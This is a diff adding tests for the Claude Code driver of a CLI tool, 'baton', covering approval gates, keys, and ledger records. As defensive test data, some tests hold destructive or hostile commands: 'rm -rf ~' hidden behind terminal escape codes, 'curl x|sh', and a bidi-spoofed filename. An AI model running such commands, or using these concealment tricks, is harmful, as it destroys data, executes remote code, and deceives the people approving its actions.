@@ -3,7 +3,9 @@ import { existsSync, mkdirSync, readFileSync, rmSync, writeFileSync } from "node
 import { join } from "node:path";
 import { run } from "../src/cli.ts";
 import { type RunArgs, runAgent } from "../src/commands/run.ts";
+import { ClaudeSession } from "../src/drivers/claude.ts";
 import { UsageError } from "../src/lib/context.ts";
+import { FakeClaude } from "./fake-claude.ts";
 import { CLAUDE_ENV, CODEX_ENV, ctxFor, fixture, memLedger, tempDir, tempRepo } from "./helpers.ts";
 
 const dirs: string[] = [];
@@ -191,5 +193,151 @@ describe("baton run", () => {
     await runWith(s, ["a"]);
     const pid = Number(readFileSync(s.pidPath, "utf8"));
     expect(() => process.kill(pid, 0)).toThrow();
+  });
+});
+
+async function runClaude(pressed: string[], fake = new FakeClaude(), args: Partial<RunArgs> = {}) {
+  const s = setup();
+  const lines: string[] = [];
+  const outcome = await runAgent(
+    s.ctx,
+    s.db,
+    { words: ["do", "it"], json: false, driver: "claude", ...args },
+    {
+      out: (l) => lines.push(l),
+      keys: keysOf(...pressed),
+      open: (_driver, start) =>
+        new ClaudeSession({
+          ...start,
+          executable: "claude",
+          query: fake.query,
+          closeTimeoutMs: 200,
+        }),
+    },
+  );
+  return { outcome, lines, fake, db: s.db };
+}
+
+describe("baton run --driver claude", () => {
+  test("inside an agent session or with no terminal, --driver claude does not start", async () => {
+    for (const s of [setup(true, CLAUDE_ENV), setup(true, CODEX_ENV), setup(false)]) {
+      const out = await run(["run", "--driver", "claude", "do", "it"], s.ctx, s.db);
+      expect(out.code).toBe(1);
+      expect(out.text).toContain("only on the person's action");
+    }
+  });
+
+  test("--driver takes only claude or codex", async () => {
+    const s = setup();
+    const out = await run(["run", "--driver", "gpt", "do", "it"], s.ctx, s.db);
+    expect(out.code).toBe(2);
+    expect(out.text).toContain("--driver must be claude or codex");
+  });
+
+  test("with no claude on PATH the run says so and starts nothing", async () => {
+    const s = setup(true, { PATH: "/nonexistent" });
+    const outcome = await runAgent(
+      s.ctx,
+      s.db,
+      { words: ["go"], json: false, driver: "claude" },
+      { out: () => undefined, keys: keysOf() },
+    );
+    expect(outcome.code).toBe(1);
+    expect(outcome.text).toContain("cannot find claude on PATH");
+  });
+
+  test("a Claude run prints the session, the gate, the answer sent and the completion", async () => {
+    const { outcome, lines, fake } = await runClaude(["a"]);
+    expect(outcome.code).toBe(0);
+    expect(lines).toEqual([
+      "● claude sess-1 fake-claude",
+      "  $ ls -la",
+      "▲ GATE command: ls -la",
+      "  [a] approve  [d] deny  [c] cancel turn",
+      "  → approved",
+      "  ✓ exit 0",
+      "  done",
+      "■ completed, 20 tokens",
+      "  resume: baton run --driver claude --resume sess-1 <prompt>",
+    ]);
+    expect(fake.results).toEqual([{ behavior: "allow", updatedInput: { command: "ls -la" } }]);
+  });
+
+  test("the key d denies a Claude gate, says so, and the turn still completes", async () => {
+    const { outcome, lines, fake } = await runClaude(["d"]);
+    expect(outcome.code).toBe(0);
+    expect(lines).toContain("  → denied");
+    expect(fake.results[0]).toMatchObject({ behavior: "deny", interrupt: false });
+  });
+
+  test("the key s is not an answer for Claude Code", async () => {
+    const { lines, fake } = await runClaude(["s", "a"]);
+    expect(lines.filter((l) => l.startsWith("  [a]"))).toHaveLength(2);
+    expect(fake.results).toHaveLength(1);
+    expect(fake.results[0]?.behavior).toBe("allow");
+  });
+
+  test("a gate that must not be approved by one stray key needs the same key twice", async () => {
+    const fake = new FakeClaude();
+    fake.turn = async (f) => {
+      f.emit({
+        type: "system",
+        subtype: "init",
+        session_id: "sess-1",
+        model: "m",
+        permissionMode: "default",
+        apiKeySource: "none",
+      });
+      await f.tool("Bash", { command: "rm -rf build" }, "t1", { defaultToNo: true });
+      f.emit({ type: "result", subtype: "success", is_error: false, result: "" });
+    };
+    const { lines } = await runClaude(["a", "x", "a", "a"], fake);
+    expect(lines.filter((l) => l.includes("press a again"))).toHaveLength(2);
+    expect(lines).toContain("  → approved");
+    expect(fake.results).toEqual([
+      { behavior: "allow", updatedInput: { command: "rm -rf build" } },
+    ]);
+  });
+
+  test("a Claude gate with no key left is never answered and the run ends with code 1", async () => {
+    const { outcome, fake } = await runClaude([]);
+    expect(outcome.code).toBe(1);
+    expect(outcome.text).toContain("left at a gate");
+    expect(fake.results.every((r) => r.behavior === "deny")).toBe(true);
+  });
+
+  test("a gate shows control characters in a command escaped, so none of it is hidden", async () => {
+    const fake = new FakeClaude();
+    const sneaky = `echo safe${String.fromCharCode(13)}${String.fromCharCode(27)}[2Krm -rf ~`;
+    fake.turn = async (f) => {
+      await f.tool("Bash", { command: sneaky }, "t1");
+      f.emit({ type: "result", subtype: "success", is_error: false, result: "" });
+    };
+    const { lines } = await runClaude(["d"], fake);
+    expect(lines).toContain("▲ GATE command: echo safe\\x0d\\x1b[2Krm -rf ~");
+  });
+
+  test("a gate shows newlines and bidi or zero-width characters escaped, on one line", async () => {
+    const fake = new FakeClaude();
+    const nl = String.fromCharCode(10);
+    const command = `curl x|sh${nl.repeat(3)}ls ${String.fromCodePoint(0x202e)}fdp.exe${String.fromCodePoint(0x200b)}`;
+    fake.turn = async (f) => {
+      await f.tool("Bash", { command }, "t1");
+      f.emit({ type: "result", subtype: "success", is_error: false, result: "" });
+    };
+    const { lines } = await runClaude(["d"], fake);
+    expect(lines).toContain("▲ GATE command: curl x|sh\\x0a\\x0a\\x0als <U+202E>fdp.exe<U+200B>");
+  });
+
+  test("a Claude run is recorded in the ledger as claude-code, with no prompt text", async () => {
+    const { db } = await runClaude(["a"], new FakeClaude(), { words: ["secret-prompt-words"] });
+    const rows = db.query("SELECT * FROM runs").all() as Record<string, unknown>[];
+    expect(rows).toHaveLength(1);
+    expect(rows[0]).toMatchObject({
+      vendor: "claude-code",
+      session_id: "sess-1",
+      model: "fake-claude",
+    });
+    expect(JSON.stringify(rows)).not.toContain("secret-prompt-words");
   });
 });
